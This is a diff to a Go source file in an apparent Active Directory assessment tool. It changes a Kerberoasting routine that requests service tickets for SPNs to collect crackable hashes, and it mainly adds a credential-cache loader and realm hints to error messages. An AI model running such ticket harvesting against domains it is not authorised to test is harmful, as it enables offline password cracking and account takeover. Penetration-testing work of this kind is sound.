@@ -10,11 +10,12 @@ import (
 	"encoding/hex"
 	"fmt"
 	"strings"
+	"time"
 
+	"github.com/Adarsh-S-R/KeylineAD/internal/krb"
 	"github.com/Adarsh-S-R/KeylineAD/internal/model"
 	"github.com/jcmturner/gokrb5/v8/client"
 	"github.com/jcmturner/gokrb5/v8/config"
-	"github.com/jcmturner/gokrb5/v8/credentials"
 )
 
 // Target is one SPN to roast and the sAMAccountName of the account that owns it. The KDC never
@@ -52,15 +53,17 @@ func Roast(cfg *model.ScanConfig, targets []Target) ([]Hash, []Failure) {
 	}
 
 	var cl *client.Client
+	hint := "" // added to a failed logon
 	switch {
 	case cfg.CCachePath != "":
-		cc, err := credentials.LoadCCache(cfg.CCachePath)
+		cc, err := krb.LoadCCache(cfg.CCachePath, time.Now())
 		if err != nil {
-			return nil, []Failure{{Err: fmt.Errorf("load ccache: %w", err)}}
+			return nil, []Failure{{Err: fmt.Errorf("--ccache: %w", err)}}
 		}
+		hint = krb.RealmHint(cc, cfg.Domain)
 		cl, err = client.NewFromCCache(cc, kconf)
 		if err != nil {
-			return nil, []Failure{{Err: fmt.Errorf("ccache client: %w", err)}}
+			return nil, []Failure{{Err: fmt.Errorf("ccache client: %w%s", err, hint)}}
 		}
 	case cfg.NTHash != "":
 		return nil, []Failure{{Err: fmt.Errorf("kerberoast needs a password or --ccache: an NT hash alone can't derive the RC4 Kerberos key through this client's API")}}
@@ -72,7 +75,7 @@ func Roast(cfg *model.ScanConfig, targets []Target) ([]Hash, []Failure) {
 	defer cl.Destroy()
 
 	if err := cl.Login(); err != nil {
-		return nil, []Failure{{Err: fmt.Errorf("kerberos AS-REQ failed: %w", err)}}
+		return nil, []Failure{{Err: fmt.Errorf("kerberos AS-REQ failed: %w%s", err, hint)}}
 	}
 
 	var hashes []Hash
@@ -80,6 +83,9 @@ func Roast(cfg *model.ScanConfig, targets []Target) ([]Hash, []Failure) {
 	for _, t := range targets {
 		tkt, _, err := cl.GetServiceTicket(t.SPN)
 		if err != nil {
+			if hint != "" {
+				err = fmt.Errorf("%w%s", err, hint)
+			}
 			fails = append(fails, Failure{SPN: t.SPN, Err: err})
 			continue
 		}
